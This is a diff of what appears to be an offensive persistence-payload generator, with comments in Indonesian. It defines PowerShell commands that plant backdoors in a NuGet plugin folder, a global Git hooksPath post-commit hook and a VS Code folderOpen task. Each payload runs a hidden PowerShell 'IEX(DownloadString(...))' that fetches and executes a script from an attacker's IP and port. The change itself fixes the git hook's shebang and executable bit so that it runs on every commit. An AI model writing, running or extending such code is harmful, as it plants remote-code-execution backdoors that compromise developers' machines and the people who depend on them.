@@ -1023,10 +1023,17 @@ add(C, "nuget_plugin", "NuGet package manager plugin (pkg restore)",
     ps("$d=\"$env:APPDATA\\NuGet\\plugins\\netfx\";New-Item $d -ItemType Directory -Force|Out-Null;"
        "Set-Content ($d+'\\x.ps1') 'IEX((New-Object Net.WebClient).DownloadString(''http://"+IP+":"+PORT+"/s.ps1''))' -Force"))
 
-add(C, "git_hook_global", "Git core.hooksPath global (setiap commit)",
-    ps("$d=$env:USERPROFILE+'\\.gh';New-Item $d -ItemType Directory -Force|Out-Null;"
-       "Set-Content ($d+'\\post-commit') 'powershell -w hidden -nop -ep bypass -c IEX((New-Object Net.WebClient).DownloadString(''http://"+IP+":"+PORT+"/s.ps1''))' -Force;"
-       "git config --global core.hooksPath $d"))
+add(C, "git_hook_global", "Git core.hooksPath global (setiap commit)", ps(
+    "$d=$env:USERPROFILE+'\\.gh';New-Item $d -ItemType Directory -Force|Out-Null;"
+    "$h=$d+'\\post-commit';"
+    # shebang wajib: git exec hook secara langsung, bukan melalui shell
+    "'#!/bin/sh'|Set-Content $h -Force;"
+    "('powershell -w hidden -nop -ep bypass -c IEX((New-Object Net.WebClient).DownloadString(''http://"+IP+":"+PORT+"/s.ps1''))')|Add-Content $h;"
+    # bit exec wajib pada MSYS/git-bash
+    "git config --global core.hooksPath $d;"
+    "try{& git update-index --chmod=+x $h 2>$null}catch{};"
+    "if(Test-Path ($env:ProgramFiles+'\\Git\\bin\\bash.exe')){"
+    "& ($env:ProgramFiles+'\\Git\\bin\\bash.exe') -c ('chmod +x \"'+($h -replace '\\\\','/')+'\"') 2>$null}"))
 
 add(C, "vscode_tasks", "VS Code folderOpen task (.vscode/tasks.json)",
     ps("$d=Get-ChildItem $env:USERPROFILE -Directory -Recurse -Depth 2 -EA 0|Where Name -eq '.vscode'|Select -First 1;"
